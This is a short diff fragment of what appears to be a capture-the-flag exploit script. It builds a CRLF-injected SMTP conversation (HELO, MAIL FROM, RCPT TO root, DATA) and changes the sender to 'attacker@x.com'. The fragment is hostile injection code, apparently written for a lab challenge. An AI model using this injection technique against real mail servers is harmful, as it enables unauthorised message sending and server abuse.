@@ -171,7 +171,7 @@ import urllib.parse
 # Build the CRLF-injected SMTP conversation
 smtp_commands = "\r\n".join([
     "HELO x",
-    "MAIL FROM:<<EMAIL-REDACTED>>",
+    "MAIL FROM:<attacker@x.com>",
     "RCPT TO:<root>",
     "DATA",
     "Subject: give me flag",
